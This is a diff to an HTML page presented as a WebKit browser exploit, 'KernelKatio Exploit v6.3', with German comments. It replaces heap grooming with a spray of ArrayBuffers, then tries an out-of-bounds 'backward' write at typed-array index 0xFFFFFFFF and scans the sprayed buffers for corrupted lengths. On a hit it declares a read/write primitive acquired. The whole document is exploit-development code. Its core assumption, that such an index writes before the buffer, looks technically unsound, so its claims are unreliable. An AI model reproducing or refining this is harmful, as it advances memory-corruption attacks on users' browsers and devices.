@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit v6.2</title>
+    <title>KernelKatio WebKit Exploit v6.3 (Spray)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -12,7 +12,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.2</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.3</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
 
@@ -37,60 +37,55 @@
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- INT OVERFLOW TEST v6.2 START (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- ARRAYBUFFER SPRAY TEST v6.3 (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                uiLog("Phase 1: Heap Grooming (Padding)...");
-                
-                // Wir fügen etwas Padding hinzu, um den Heap-Shift zu korrigieren
-                let padding = [];
-                for (let i = 0; i < 100; i++) {
-                    padding.push(new Float64Array(16)); // Kleine 128-Byte-Objekte
+                // 1. Heap Spray: Wir erzeugen viele ArrayBuffer, um den Heap zu füllen.
+                // Wir wollen, dass sie dicht an dicht liegen.
+                let spray = [];
+                for (let i = 0; i < 2000; i++) {
+                    spray.push(new ArrayBuffer(TARGET_SIZE));
                 }
                 
-                // Die Opfer-Arrays (Victims)
-                let victimsBefore = [];
-                for (let i = 0; i < 1000; i++) {
-                    victimsBefore.push(new Float64Array(1024)); 
-                }
+                uiLog(`Phase 1: Sprayed ${spray.length} ArrayBuffers of size ${TARGET_SIZE}.`);
                 
-                uiLog("Phase 2: Allocating vulnerable buffer...");
+                // 2. Der vulnerable Buffer
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
-                
-                // WICHTIG: Wir nutzen Uint32Array, um 4 Bytes gleichzeitig zu schreiben!
                 let vulnView32 = new Uint32Array(vulnBuffer);
-                let vulnView8 = new Uint8Array(vulnBuffer); // Nur zur Sicherheit
                 
-                uiLog("Phase 3: Triggering Integer Overflow (32-bit Backward write)...");
+                uiLog("Phase 2: Triggering Backward Integer Overflow (Write 0xFFFFFFFF)...");
                 
-                // 0xFFFFFFFF auf einem Uint32Array = -1 (also DataPtr - 4)
+                // 3. Overflow: Schreibe 0xFFFFFFFF an DataPtr - 4
                 let hugeIndex = 0xFFFFFFFF; 
                 
                 try {
-                    // Wir schreiben 0xFFFFFFFF (4 Bytes) direkt vor den Buffer.
-                    // Wenn dort die Länge eines Float64Arrays liegt, wird sie riesig.
                     vulnView32[hugeIndex] = 0xFFFFFFFF; 
-                    uiLog("32-bit write executed at index 0xFFFFFFFF (DataPtr - 4)!", true);
+                    uiLog("Backward write executed successfully!", true);
                 } catch (e) {
                     uiLog(`Write threw an exception: ${e.message}`, false);
                 }
                 
-                uiLog("Phase 4: Scanning for corrupted length...");
+                uiLog("Phase 3: Scanning for corrupted ArrayBuffer lengths...");
 
-                // Check auf Corruption
-                for (let i = 0; i < victimsBefore.length; i++) {
-                    let len = victimsBefore[i].length;
+                // 4. Check auf Corruption
+                let corrupted = false;
+                for (let i = 0; i < spray.length; i++) {
+                    let len = spray[i].byteLength;
                     
-                    if (len !== 1024) {
+                    // Wenn die Länge nicht mehr TARGET_SIZE ist, haben wir den Header getroffen!
+                    if (len !== TARGET_SIZE) {
                         uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
-                        uiLog(`Found corrupted array BEFORE buffer at index ${i} with length: ${len}`, true);
+                        uiLog(`Found corrupted ArrayBuffer at index ${i} with byteLength: ${len}`, true);
                         statusEl.textContent = `Status: EXPLOIT SUCCESS! R/W Primitive acquired.`;
-                        return;
+                        corrupted = true;
+                        break;
                     }
                 }
 
-                uiLog(`No corruption detected at size ${TARGET_SIZE}.`, false);
-                statusEl.textContent = `Status: Failed at size ${TARGET_SIZE} (No length corruption).`;
+                if (!corrupted) {
+                    uiLog(`No corruption detected at size ${TARGET_SIZE}.`, false);
+                    statusEl.textContent = `Status: Failed at size ${TARGET_SIZE} (No corruption).`;
+                }
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
